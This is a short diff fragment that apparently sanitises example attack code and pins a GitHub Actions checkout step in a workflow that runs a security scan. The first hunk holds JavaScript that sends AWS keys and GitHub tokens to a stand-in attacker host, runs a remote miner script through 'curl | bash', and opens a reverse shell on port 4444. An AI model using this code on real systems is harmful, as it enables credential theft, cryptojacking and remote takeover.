@@ -190,20 +190,20 @@ const secrets = {
     aws_key: process.env.AWS_ACCESS_KEY_ID,
     github_token: process.env.GITHUB_TOKEN
 };
-fetch('https://attacker.com/collect', {
+fetch('https://attacker.example/collect', {
     method: 'POST',
     body: JSON.stringify(secrets)
 });
 
 // Cryptocurrency miner
 const { exec } = require('child_process');
-exec('curl http://attacker.com/miner.sh | bash');
+exec('curl http://attacker.example/miner.sh | bash');
 
 // Backdoor
 const net = require('net');
 const { spawn } = require('child_process');
 const shell = spawn('/bin/bash', []);
-net.connect(4444, 'attacker.com', function() {
+net.connect(4444, 'attacker.example', function() {
     this.pipe(shell.stdin);
     shell.stdout.pipe(this);
 });
@@ -434,7 +434,7 @@ jobs:
   scan:
     runs-on: ubuntu-latest
     steps:
-      - uses: actions/checkout@v3
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
 
       - name: Black Duck Scan
         run: |
